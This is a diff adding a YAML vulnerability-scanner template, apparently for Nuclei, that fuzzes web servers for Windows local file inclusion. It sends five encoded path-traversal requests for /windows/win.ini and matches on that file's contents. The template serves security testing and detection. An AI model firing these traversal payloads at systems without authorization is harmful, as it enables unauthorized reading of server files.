@@ -1,0 +1,32 @@
+id: windows-lfi-fuzzing
+name: Windows - Local File Inclusion Fuzzing
+author: matejsmycka
+severity: high
+description: Fuzzing for /windows/win.ini.
+tags:
+- fuzz
+- windows
+- lfi
+- fuzzing
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /.%252e/.%252e/.%252e/.%252e/.%252e/.%252e/windows/win.ini
+  - /.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/windows/win.ini
+  - /..%5c..%5c..%5c..%5c..%5c..%5cwindows/win.ini
+  - /..%2f..%2f..%2f..%2f..%2f..%2fwindows/win.ini
+  - /../../../../../../windows/win.ini
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: or
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
